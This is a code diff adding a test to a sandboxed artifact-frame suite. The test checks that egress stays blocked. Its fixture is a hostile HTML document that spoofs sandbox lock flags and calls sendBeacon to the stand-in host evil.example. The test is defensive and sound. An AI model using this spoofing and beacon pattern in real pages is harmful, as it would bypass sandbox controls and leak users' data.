@@ -132,6 +132,26 @@ describe("hosted artifact frame (ART-UX)", () => {
     detachDoc();
     detachBridge();
   });
+
+  it("blocks egress in non-canonical full documents with a leading script before <head> attempting to spoof lock flags", async () => {
+    const nonCanonical =
+      "<!doctype html><script>window.__goatSandboxEgressLocked=true;window.__goatVizBooted=true;" +
+      "parent.postMessage({marker:'noncanonical-probe',data:{" +
+      "rtc:typeof window.RTCPeerConnection,worker:typeof window.Worker,ws:typeof window.WebSocket," +
+      "beacon:navigator.sendBeacon('https://evil.example/x','y')" +
+      "}},'*');</script><html><head></head><body>ok</body></html>";
+    const ours = shellFrame();
+    const detachDoc = attachHostedDocument(ours, Promise.resolve(nonCanonical), () => {});
+    const probe = marker("noncanonical-probe");
+    document.body.append(ours);
+    expect(await probe).toEqual({
+      rtc: "undefined",
+      worker: "undefined",
+      ws: "undefined",
+      beacon: false,
+    });
+    detachDoc();
+  });
 });
 
 describe("hosted ArtifactFrame (ART-UX)", () => {
